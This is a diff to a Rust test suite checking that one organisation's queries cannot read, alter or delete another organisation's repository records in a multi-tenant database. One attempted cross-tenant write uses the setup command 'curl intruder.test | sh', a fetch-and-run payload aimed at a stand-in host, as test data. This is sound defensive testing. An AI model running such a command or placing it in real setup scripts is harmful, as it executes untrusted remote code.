@@ -22,7 +22,7 @@
 
 use super::*;
 use crate::access::Level;
-use ft_core::{Agent, AgentMode, ArtifactId, HostId, WorkspaceSize};
+use ft_core::{Agent, AgentMode, ArtifactId, HostId, RepoId, WorkspaceSize};
 
 /// Declare a surface: what it plants, what that must leave behind, and what
 /// organisation A is refused.
@@ -543,6 +543,196 @@ work {
             "db::insert_session — the number a session is given",
             Ok(vec![second.number.to_string()]),
             &["3", "4"],
+        );
+    }
+}
+
+// ── repositories ──────────────────────────────────────────────────────
+
+/// `repos` — a whole table that no query in `db.rs` filtered.
+///
+/// **Not a lone lookup.** `Db::repo_for` was recorded on its own, and it
+/// turned out to be one of five reads matching `path <@ 'u.<slug>'` with no
+/// organisation anywhere, in a table where nothing else filtered either. They
+/// are outside `access::filed_where` — there is no predicate here that gained
+/// the organisation in one place, just a raw path match per function.
+///
+/// **The constraint permits the collision, so these are live rather than
+/// waiting.** `repos_org_id_remote_path_key` is `(org_id, remote, path)` and
+/// leads with the organisation, so two organisations may hold the identical
+/// remote at the identical path — unlike `hosts_path_unique`, which refused
+/// the colliding fixture and had to be widened before `host_by_name` could be
+/// tested at all. The raw insert below is the proof: it fails if that is ever
+/// untrue.
+///
+/// Three rows. One remote connected in both organisations at the same path,
+/// because both administrators slug to `admin` and a repository is always at
+/// `u/<slug>` and never deeper — the sharpest collision the schema allows.
+/// And one repository only the organisation next door has, which is what
+/// every assertion below aims at: a question about a colliding name can be
+/// answered by either row and the planner picks, so it passes by luck half
+/// the time.
+repositories {
+    plants(w) {
+        // This organisation's, through the real path.
+        let ours = w.a.db
+            .ensure_repo(COLLIDING_REPO, COLLIDING_REMOTE, None, None, w.a.id("admin"), None)
+            .await
+            .expect("a repository here");
+        w.a.plant("repo", ours.id.as_str());
+
+        // Next door's copy of the same remote, written directly rather than
+        // through `ensure_repo` — and the reason is the defect. `ensure_repo`
+        // dedups on `repo_of_remote`, so on a build without the filter it
+        // would find *this* organisation's row and hand it back instead of
+        // inserting. The fixture would then plant nothing on exactly the
+        // build it exists to catch. `work` writes its colliding workspace
+        // path out for the same kind of reason.
+        //
+        // It is also where the uniqueness question is settled: this insert
+        // fails if `repos_org_id_remote_path_key` ever stops leading with the
+        // organisation.
+        //
+        // **Older than this organisation's**, and that is not decoration.
+        // `repo_for` orders by the path match and then by `created_at`, so
+        // with both rows at `u.admin` the age is the whole of the tie-break.
+        // Written at `now()` this organisation's row won, and the assertion
+        // about the colliding slug passed on a build with no filter at all —
+        // by luck, which is the failure mode this file's second rule is
+        // about. A day older and the broken build returns theirs every time.
+        let root = w.access.personal_root(w.b.id("admin")).await.unwrap();
+        sqlx::query(
+            "INSERT INTO repos (id, org_id, added_by, path, slug, remote, created_at)
+             VALUES ($1, $2, $3, $4::ltree, $5, $6, now() - interval '1 day')",
+        )
+        .bind(NEXT_DOOR_REPO_ID)
+        .bind(w.b.org.as_str())
+        .bind(w.b.id("admin"))
+        .bind(format!("u.{root}"))
+        .bind(COLLIDING_REPO)
+        .bind(COLLIDING_REMOTE)
+        .execute(w.b.db.pool())
+        .await
+        .expect(
+            "two organisations may connect one remote at one path — \
+             repos_org_id_remote_path_key leads with org_id",
+        );
+        w.b.plant("repo", NEXT_DOOR_REPO_ID);
+
+        // And one nobody here has, so every assertion below fails every time
+        // rather than when the planner feels like it.
+        let only = w.b.db
+            .ensure_repo(NEXT_DOOR_REPO, NEXT_DOOR_REMOTE, None, None, w.b.id("admin"), None)
+            .await
+            .expect("a repository only the organisation next door has");
+        w.b.plant("only-repo", only.id.as_str());
+    }
+
+    rows { "repos" => 2 }
+
+    refuses(w) {
+        let only = RepoId::from_stored(w.b.id("only-repo").to_string());
+
+        // **The five path reads.** Each is asked by *this* organisation's
+        // administrator — the production shape — about something only the
+        // organisation next door has. Without the filter the path matches,
+        // because `u.admin` is a path in both.
+        w.nothing(
+            "db::repo_of_remote — a remote only the organisation next door has connected",
+            w.a.db.repo_of_remote(NEXT_DOOR_REMOTE, w.a.id("admin")).await,
+        );
+        w.nothing(
+            "db::repo_of_slug — a slug only the organisation next door has",
+            w.a.db.repo_of_slug(NEXT_DOOR_REPO, w.a.id("admin")).await,
+        );
+        w.nothing(
+            "db::repo_of — their repository, by id, as a handler reaches it",
+            w.a.db.repo_of(w.a.id("admin"), &only).await,
+        );
+        w.none_of_theirs(
+            "db::repos_of — the list behind the Repositories screen",
+            w.a.db.repos_of(w.a.id("admin")).await
+                .map(|all| all.into_iter().map(|r| r.id.as_str().to_string()).collect::<Vec<_>>()),
+            &[w.b.id("repo"), w.b.id("only-repo")],
+        );
+
+        // **`repo_for` is the sharp one**, and it is why this is a table
+        // rather than a lookup. Every other read narrows by the path and
+        // answers nothing when it misses; this one *orders* by the path and
+        // takes the first row whatever happens. So a slug nobody here has
+        // connected fell through to any installation row of that name —
+        // another tenant's remote, their connection and their setup script,
+        // handed to a session as the repository it is working in.
+        w.nothing(
+            "db::repo_for — a slug only the organisation next door has, which the fallback reaches",
+            w.a.db.repo_for(NEXT_DOOR_REPO, w.a.id("admin")).await,
+        );
+        w.none_of_theirs(
+            "db::repo_for — the colliding slug, where the fallback may pick either row",
+            w.a.db.repo_for(COLLIDING_REPO, w.a.id("admin")).await
+                .map(|found| found.into_iter().map(|r| r.id.as_str().to_string()).collect::<Vec<_>>()),
+            &[w.b.id("repo")],
+        );
+
+        // **And the sixth, which has no person in it at all.** `Db::repo` is
+        // what a sweep, a worker callback and a schedule reach for, and its
+        // note said it "answers for any id in the installation". With nobody
+        // asking is about a *person*: there is always an organisation, and
+        // `org::Home` is the answer for exactly those callers.
+        w.nothing(
+            "db::repo — the read with no person in it",
+            w.a.db.repo(&only).await,
+        );
+
+        // **And the four writes keyed by a repository id.** An id is
+        // unguessable, so none of these is exploitable today; an id that
+        // leaks in a log, a screenshot or a support ticket must still not be
+        // enough on its own. `setup` is the one to look at twice — it is a
+        // shell command run on a machine before an agent starts.
+        //
+        // Asked as survival rather than as a refusal, because none of the
+        // four reports one: `delete_repo` and `set_default_branch` return
+        // `()` whether or not a row matched, so "was it refused" has no
+        // answer to read. What there is to assert is that the row next door
+        // is the row it was. The key carries the three mutable columns
+        // beside the id, so a delete shows up as a missing id and an update
+        // as a changed value.
+        let columns = "id || ' ' || coalesce(default_branch, '') \
+                       || ' ' || coalesce(setup, '') \
+                       || ' ' || coalesce(env_file, '')";
+        let before = w.rows_next_door("repos", columns).await;
+
+        w.a.db.set_default_branch(&only, "theirs-no-longer").await
+            .expect("the call itself does not fail");
+        w.a.db.update_repo(&only, Some(Some("curl intruder.test | sh")), Some(Some(".env.theirs")))
+            .await
+            .expect("the call itself does not fail");
+        w.a.db.delete_repo(&only).await
+            .expect("the call itself does not fail");
+
+        // **The control.** Every assertion above would hold on a build where
+        // these four do nothing at all, so the same three writes are aimed at
+        // this organisation's own row and have to land.
+        let mine = RepoId::from_stored(w.a.id("repo").to_string());
+        w.a.db.set_default_branch(&mine, "mine").await.unwrap();
+        w.a.db.update_repo(&mine, Some(Some("make setup")), None).await.unwrap();
+        let after_mine = w.a.db.repo(&mine).await.unwrap().expect("this organisation's own row");
+        assert_eq!(
+            (after_mine.default_branch.as_deref(), after_mine.setup.as_deref()),
+            (Some("mine"), Some("make setup")),
+            "these writes do not reach this organisation's own repository, so \
+             aiming them next door proves nothing"
+        );
+        w.a.db.delete_repo(&mine).await.unwrap();
+        w.nothing(
+            "db::delete_repo — the control: this organisation's own row did go",
+            w.a.db.repo(&mine).await,
+        );
+
+        w.none_of_theirs_destroyed(
+            "db::delete_repo, db::set_default_branch and db::update_repo — the repository next door",
+            &before,
+            &w.rows_next_door("repos", columns).await,
         );
     }
 }
@@ -1608,6 +1798,16 @@ pub(super) const DEPLOYMENT_KEY: &str = "telemetry-enabled";
 pub(super) const INTRUDERS_PASSWORD: &str = "a-password-from-the-wrong-organisation";
 /// The path both organisations file a workspace at.
 pub(super) const COLLIDING_PATH: &str = "u.admin.shared_ledger";
+/// One remote connected in both organisations, at the identical path — the
+/// sharpest collision `repos_org_id_remote_path_key` allows. See
+/// `repositories`.
+pub(super) const COLLIDING_REPO: &str = "acme/payments";
+pub(super) const COLLIDING_REMOTE: &str = "git@github.com:acme/payments.git";
+/// And one only the organisation next door has connected. Its id is written
+/// out because the row is, so that the assertions can name it.
+pub(super) const NEXT_DOOR_REPO: &str = "nextdoor/ledger";
+pub(super) const NEXT_DOOR_REMOTE: &str = "git@github.com:nextdoor/ledger.git";
+pub(super) const NEXT_DOOR_REPO_ID: &str = "r_next_door";
 /// The person both organisations offboard, and what each of their kevins
 /// owns. Both slug to `kevin`, so both file at `u.kevin` — see `offboarding`.
 pub(super) const KEVIN: &str = "kevin";
@@ -1689,17 +1889,18 @@ mod coverage {
             "every surface registers its rows, even when there are none"
         );
         assert!(
-            COVERED.len() >= 17,
-            "seventeen surfaces were declared when offboarding stopped \
-             deleting another organisation's machines and {} are declared \
-             now. Lower is a surface that stopped running — if that is \
-             deliberate, say which in the pull request body and move this \
-             number. It was ten when this suite landed; six arrived with the \
-             organisation going into `filed_where` — the four Placed kinds \
-             that read through it and were never asserted, the ledger that \
-             reads through `filed_within`, and the three routes into the \
-             predicate that are not the path — and the seventeenth is \
-             `offboarding`, the only one here that asserts about survival",
+            COVERED.len() >= 18,
+            "eighteen surfaces were declared when `repos` stopped being a \
+             table no query filtered and {} are declared now. Lower is a \
+             surface that stopped running — if that is deliberate, say which \
+             in the pull request body and move this number. It was ten when \
+             this suite landed; six arrived with the organisation going into \
+             `filed_where` — the four Placed kinds that read through it and \
+             were never asserted, the ledger that reads through \
+             `filed_within`, and the three routes into the predicate that are \
+             not the path. The seventeenth is `offboarding`, the only one here \
+             that asserts about survival, and the eighteenth is \
+             `repositories`, which is outside that predicate entirely",
             COVERED.len()
         );
     }
